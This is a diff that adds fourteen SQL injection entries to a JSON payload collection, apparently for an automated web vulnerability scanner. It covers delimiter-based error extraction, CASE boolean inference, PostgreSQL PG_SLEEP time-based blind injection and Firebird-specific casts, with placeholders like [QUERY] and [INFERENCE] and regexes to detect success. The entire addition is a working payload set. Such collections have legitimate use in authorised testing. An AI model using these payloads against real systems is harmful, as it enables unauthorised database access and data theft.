@@ -81790,5 +81790,159 @@
       "expected_status_code": 200,
       "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
     }
+  },
+  {
+    "payload_id": "OWP-474952",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT '[DELIMITER_START]'||([QUERY])||'[DELIMITER_STOP]')",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474953",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT '[DELIMITER_START]'||([QUERY])||'[DELIMITER_STOP]' FROM RDB$DATABASE)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474954",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT '[DELIMITER_START]'||(CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END)||'[DELIMITER_STOP]')",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474955",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT '[DELIMITER_START]'||(CASE [RANDNUM] WHEN [RANDNUM] THEN 1 ELSE 0 END)||'[DELIMITER_STOP]' FROM RDB$DATABASE)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474956",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "PostgreSQL",
+    "injection_point": "query_parameter",
+    "payload_string": ";SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474957",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT (CASE WHEN ([INFERENCE]) THEN [ORIGVALUE] ELSE (SELECT [ORIGVALUE] UNION SELECT NULL) END))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474958",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [ORIGVALUE] ELSE (SELECT [ORIGVALUE] UNION SELECT NULL) END))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474959",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "PostgreSQL",
+    "injection_point": "query_parameter",
+    "payload_string": "AND [RANDNUM]=(SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474960",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "PostgreSQL",
+    "injection_point": "query_parameter",
+    "payload_string": "OR [RANDNUM]=(SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474961",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "PostgreSQL",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474962",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "BIN_SHL(CAST('[DELIMITER_START]'||([QUERY])||'[DELIMITER_STOP]' AS BIGINT),1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474963",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": ",BIN_SHL(CAST('[DELIMITER_START]'||([QUERY])||'[DELIMITER_STOP]' AS BIGINT),1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474964",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "BIN_SHL(CAST('[DELIMITER_START]'||(SELECT CASE [RANDNUM] WHEN [RANDNUM] THEN 1 ELSE 0 END FROM RDB$DATABASE)||'[DELIMITER_STOP]' AS BIGINT),1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474965",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": ",BIN_SHL(CAST('[DELIMITER_START]'||(SELECT CASE [RANDNUM] WHEN [RANDNUM] THEN 1 ELSE 0 END FROM RDB$DATABASE)||'[DELIMITER_STOP]' AS BIGINT),1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
   }
 ]
